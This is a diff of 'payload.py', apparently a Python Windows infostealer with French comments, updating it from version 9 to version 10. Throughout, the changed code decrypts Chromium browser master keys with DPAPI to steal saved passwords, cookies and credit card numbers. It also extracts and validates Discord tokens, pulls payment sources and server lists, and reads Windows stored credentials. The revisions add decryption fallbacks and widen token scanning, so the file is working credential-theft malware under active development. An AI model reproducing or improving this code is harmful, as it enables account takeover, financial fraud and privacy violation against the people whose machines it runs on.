@@ -1,4 +1,4 @@
-# payload.py — v9
+# payload.py — v10
 import os, sys, time, ctypes, hashlib, platform, socket, subprocess
 import threading, base64, json, shutil, zipfile, re, struct, random, wave
 from ctypes import wintypes
@@ -223,6 +223,7 @@ def _extract_app_bound_key():
     except Exception:
         pass
     return None
+
 # ── browser key ───────────────────────────────────────────────────────────────
 
 def _browser_key(base: Path, browser: str = ""):
@@ -231,20 +232,18 @@ def _browser_key(base: Path, browser: str = ""):
         if ab:
             return ab
     try:
+        import win32crypt
         ls = base / "Local State"
         if not ls.exists():
             return None
         with open(ls, encoding="utf-8") as f:
             data = json.load(f)
         enc = base64.b64decode(data["os_crypt"]["encrypted_key"])[5:]
-        # Import direct sans passer par _import()
-        import win32crypt
         key = win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
-        if key and len(key) in (16, 32):
+        if key and len(key) >= 16:
             return key
     except Exception:
         pass
-    # Fallback : lecture raw regex si json.load a foiré
     try:
         import win32crypt
         ls = base / "Local State"
@@ -254,12 +253,11 @@ def _browser_key(base: Path, browser: str = ""):
             if m:
                 enc = base64.b64decode(m.group(1))[5:]
                 key = win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
-                if key and len(key) in (16, 32):
+                if key and len(key) >= 16:
                     return key
     except Exception:
         pass
     return None
-
 
 # ── AES-GCM ───────────────────────────────────────────────────────────────────
 
@@ -272,7 +270,7 @@ def _aes_decrypt(buff: bytes, key: bytes) -> str:
         return ""
     attempts = []
     if len(buff) > 3 and buff[:3] in (b"v10", b"v20"):
-        attempts += [(3, 15), (3, 15)]
+        attempts += [(3, 15)]
     attempts += [(0, 12), (3, 12), (3, 15), (0, 15)]
     for nonce_off, ct_off in attempts:
         if len(buff) < ct_off + 16:
@@ -290,8 +288,8 @@ def _aes_decrypt(buff: bytes, key: bytes) -> str:
         except Exception:
             continue
     try:
-        w32 = _import("win32crypt")
-        return w32.CryptUnprotectData(buff, None, None, None, 0)[1].decode("utf-8", errors="replace")
+        import win32crypt
+        return win32crypt.CryptUnprotectData(buff, None, None, None, 0)[1].decode("utf-8", errors="replace")
     except Exception:
         pass
     return ""
@@ -660,8 +658,8 @@ def steal_browsers():
                     pwd = _aes_decrypt(pwd_enc, key) if key else ""
                     if not pwd:
                         try:
-                            w32 = _import("win32crypt")
-                            pwd = w32.CryptUnprotectData(pwd_enc, None, None, None, 0)[1].decode(errors="replace")
+                            import win32crypt
+                            pwd = win32crypt.CryptUnprotectData(pwd_enc, None, None, None, 0)[1].decode(errors="replace")
                         except Exception:
                             pwd = "[KO]"
                     if user or (pwd and pwd != "[KO]"):
@@ -671,7 +669,7 @@ def steal_browsers():
             finally:
                 _tmp_cleanup(tmp)
     _send_text_tagged(results, "BROWSER CREDS",
-                      empty_msg=f"*0 credentials*\n" + "\n".join(diag),
+                      empty_msg="*0 credentials*\n" + "\n".join(diag),
                       footer="\n".join(diag))
 
 def steal_cookies():
@@ -700,8 +698,8 @@ def steal_cookies():
                         val = _aes_decrypt(enc_val, key) if (enc_val and key) else ""
                         if not val and enc_val:
                             try:
-                                w32  = _import("win32crypt")
-                                val  = w32.CryptUnprotectData(enc_val, None, None, None, 0)[1].decode(errors="replace")
+                                import win32crypt
+                                val = win32crypt.CryptUnprotectData(enc_val, None, None, None, 0)[1].decode(errors="replace")
                             except Exception:
                                 val = ""
                         results.append(f"{host}\t{'TRUE' if secure else 'FALSE'}\t{path_}\tTRUE\t{exp}\t{name}\t{val}")
@@ -766,8 +764,8 @@ def steal_cc():
                     number = _aes_decrypt(enc, key) if key else ""
                     if not number:
                         try:
-                            w32    = _import("win32crypt")
-                            number = w32.CryptUnprotectData(enc, None, None, None, 0)[1].decode(errors="replace")
+                            import win32crypt
+                            number = win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1].decode(errors="replace")
                         except Exception:
                             number = enc.hex()
                     if name or number:
@@ -859,7 +857,6 @@ def steal_extensions():
     send_tagged("EXTENSIONS", "*Exfiltré:* " + (", ".join(results) if results else "aucun"))
 
 def steal_discord():
-    import tempfile
     ap = os.getenv("APPDATA", "")
     la = os.getenv("LOCALAPPDATA", "")
     DISCORD_INSTALLS = {
@@ -872,8 +869,8 @@ def steal_discord():
     }
     PATTERN = re.compile(
         r"(dQw4w9WgXcQ:[A-Za-z0-9+/=]{40,})"
-        r"|([A-Za-z0-9_-]{24,28}\.[A-Za-z0-9_-]{6}\.[A-Za-z0-9_-]{27,45})"
-        r"|(mfa\.[A-Za-z0-9_-]{84,})"
+        r"|([A-Za-z0-9_-]{24,30}\.[A-Za-z0-9_-]{4,8}\.[A-Za-z0-9_-]{25,50})"
+        r"|(mfa\.[A-Za-z0-9_-]{80,})"
         r"|(Bot [A-Za-z0-9_-]{59,})"
     )
     NITRO_TYPES = {0: "None", 1: "Classic", 2: "Nitro", 3: "Basic"}
@@ -887,23 +884,44 @@ def steal_discord():
         ls = base / "Local State"
         if not ls.exists(): return None, "absent"
         try:
+            import win32crypt
             data = json.loads(ls.read_text(encoding="utf-8"))
             enc  = base64.b64decode(data["os_crypt"]["encrypted_key"])[5:]
-            w32  = _import("win32crypt")
-            return w32.CryptUnprotectData(enc, None, None, None, 0)[1], None
+            key  = win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
+            if key and len(key) >= 16:
+                return key, None
+            return None, "clé trop courte"
         except Exception as e:
+            # fallback regex
+            try:
+                import win32crypt
+                raw = ls.read_bytes()
+                m   = re.search(rb'"encrypted_key"\s*:\s*"([A-Za-z0-9+/=]+)"', raw)
+                if m:
+                    enc = base64.b64decode(m.group(1))[5:]
+                    key = win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
+                    if key and len(key) >= 16:
+                        return key, None
+            except Exception:
+                pass
             return None, str(e)
 
     def _decrypt(raw, key):
         if raw.startswith("dQw4w9WgXcQ:"):
             if not key: return None, "no key"
             try:
+                # essai 1 : padding standard
                 payload = base64.b64decode(raw.split(":", 1)[1] + "==")
                 r = _discord_aes_decrypt(payload, key)
                 if r and len(r) > 20: return r, None
+                # essai 2 : sans padding ajouté
                 payload2 = base64.b64decode(raw.split(":", 1)[1])
                 r2 = _discord_aes_decrypt(payload2, key)
                 if r2 and len(r2) > 20: return r2, None
+                # essai 3 : urlsafe
+                payload3 = base64.urlsafe_b64decode(raw.split(":", 1)[1] + "==")
+                r3 = _discord_aes_decrypt(payload3, key)
+                if r3 and len(r3) > 20: return r3, None
                 return None, "decrypt vide"
             except Exception as e:
                 return None, str(e)
@@ -911,11 +929,17 @@ def steal_discord():
         return (t, None) if len(t) > 50 else (None, "trop court")
 
     def _validate(tok):
-        hdrs = {"Authorization": tok, "Content-Type": "application/json",
-                "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/127.0.0.0"}
+        hdrs = {
+            "Authorization": tok,
+            "Content-Type":  "application/json",
+            "User-Agent":    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/127.0.0.0",
+        }
         for attempt in range(3):
             try:
-                r = _session().get("https://discord.com/api/v9/users/@me", headers=hdrs, timeout=12)
+                r = _session().get(
+                    "https://discord.com/api/v9/users/@me",
+                    headers=hdrs, timeout=12,
+                )
                 if r.status_code == 200: return r.json(), None
                 if r.status_code == 429:
                     time.sleep(min(float(r.json().get("retry_after", 2)), 10))
@@ -927,8 +951,10 @@ def steal_discord():
 
     def _payments(tok):
         try:
-            r = _session().get("https://discord.com/api/v9/users/@me/billing/payment-sources",
-                               headers={"Authorization": tok}, timeout=8)
+            r = _session().get(
+                "https://discord.com/api/v9/users/@me/billing/payment-sources",
+                headers={"Authorization": tok}, timeout=8,
+            )
             if not r.ok: return "    aucun"
             lines = []
             for pm in r.json():
@@ -942,8 +968,10 @@ def steal_discord():
 
     def _guilds(tok):
         try:
-            r = _session().get("https://discord.com/api/v9/users/@me/guilds",
-                               headers={"Authorization": tok}, timeout=8)
+            r = _session().get(
+                "https://discord.com/api/v9/users/@me/guilds",
+                headers={"Authorization": tok}, timeout=8,
+            )
             if not r.ok: return "?"
             g = r.json()
             return f"{len(g)} serveurs — {', '.join(x.get('name','?') for x in g[:5])}"
@@ -962,7 +990,12 @@ def steal_discord():
             diag_c.append(f"  [{name}] clé: {kerr}")
         found = 0
         if ldb.exists():
-            for f in list(ldb.glob("*.ldb")) + list(ldb.glob("*.log")):
+            # élargi : ldb + log + MANIFEST
+            files = (list(ldb.glob("*.ldb"))
+                   + list(ldb.glob("*.log"))
+                   + list(ldb.glob("MANIFEST-*"))
+                   + list(ldb.glob("CURRENT")))
+            for f in files:
                 try:
                     for m in PATTERN.finditer(f.read_bytes().decode("utf-8", errors="ignore")):
                         raw = m.group(0)
@@ -1324,8 +1357,8 @@ def cmd_microphone(seconds: int = 10):
 def cmd_passwords():
     results = []
     try:
-        win32cred = _import("win32cred")
-        creds     = win32cred.CredEnumerate(None, 0)
+        import win32cred
+        creds = win32cred.CredEnumerate(None, 0)
         for c in (creds or []):
             target = c.get("TargetName", "?")
             user   = c.get("UserName", "?")
@@ -1599,7 +1632,7 @@ def steal_all():
 
 def _check_deps() -> str:
     missing = []
-    for mod in ["win32crypt","Crypto.Cipher.AES","mss","keyboard","psutil","PIL","pyaudio","win32cred"]:
+    for mod in ["win32crypt","win32cred","Crypto.Cipher.AES","mss","keyboard","psutil","PIL","pyaudio"]:
         try: _import(mod)
         except Exception: missing.append(mod)
     return "OK" if not missing else "MISSING: " + ", ".join(missing)
